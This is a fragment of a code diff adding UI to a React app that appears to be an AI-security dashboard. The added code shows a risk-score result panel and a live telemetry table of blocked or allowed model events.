+                                <span>RISK SCORE: {lastResult.risk_score}/100</span>
+                              )}
+                            </div>
+                            {lastResult.message && <p className="mt-1 text-xs">{lastResult.message}</p>}
+                            {lastResult.triggers?.length > 0 && (
+                              <ul className="mt-2 list-disc list-inside text-xs opacity-90">
+                                {lastResult.triggers.map((t, i) => (
+                                  <li key={i}>{t}</li>
+                                ))}
+                              </ul>
+                            )}
+                          </div>
+                        )}
+                      </div>
+                    )}
+
+                    <div className="bg-slate-900 border border-slate-800 rounded-xl overflow-hidden">
+                      <div className="p-4 border-b border-slate-800 font-semibold text-sm flex justify-between items-center">
+                        <span>Live Security Telemetry Feed</span>
+                        <span className="text-xs text-slate-400 font-normal">Auto-syncing every 4s</span>
+                      </div>
+                      <div className="overflow-x-auto">
+                        <table className="w-full text-left text-xs">
+                          <thead className="bg-slate-950 text-slate-400 uppercase">
+                            <tr>
+                              <th className="p-3">Event ID</th>
+                              <th className="p-3">Source / Target</th>
+                              <th className="p-3">Status</th>
+                              <th className="p-3">Risk</th>
+                              <th className="p-3">Payload / Tool Call</th>
+                              <th className="p-3">Latency</th>
+                            </tr>
+                          </thead>
+                          <tbody className="divide-y divide-slate-800">
+                            {logs.map((log) => (
+                              <tr key={log.id} className="hover:bg-slate-800/40">
+                                <td className="p-3 font-mono text-slate-400">{log.id}</td>
+                                <td className="p-3 font-mono text-cyan-300">{log.model}</td>
+                                <td className="p-3">
+                                  <span
+                                    className={`px-2 py-0.5 rounded font-semibold ${
+                                      log.status === "BLOCKED"
+                                        ? "bg-rose-500/20 text-rose-400"
+                                        : "bg-emerald-500/20 text-emerald-400"
+                                    }`}
+                                  >
+                                    {log.status}
+                                  </span>
+                                </td>
+                                <td className="p-3 font-bold">{log.risk_score}/100</td>
+                                <td className="p-3 text-slate-300 max-w-md truncate">{log.prompt_preview}</td>
+                                <td className="p-3 text-slate-400">{log.latency_ms} ms</td>
+                              </tr>
+                            ))}
+                          </tbody>
+                        </table>
+                      </div>
+                    </div>
+                  </>
+                )}
               </main>
 
               <footer className="relative z-30 max-w-6xl mx-auto mt-6 mb-4">
@@ -707,7 +906,9 @@ export default function App() {
                     <div className="flex items-center gap-2.5 text-slate-100">
                       <span className="h-2 w-2 rounded-full bg-cyan-400 shadow-[0_0_12px_rgba(34,211,238,0.85)]" />
                       <span className="text-slate-300">developed by</span>
-                      <span className="font-semibold tracking-wider text-white drop-shadow-[0_1px_6px_rgba(0,0,0,0.8)]">ASWINI</span>
+                      <span className="font-semibold tracking-wider text-white drop-shadow-[0_1px_6px_rgba(0,0,0,0.8)]">
+                        ASWINI
+                      </span>
                     </div>
                     <a
                       href="mailto:aswinimohanty@013.gmail.com"
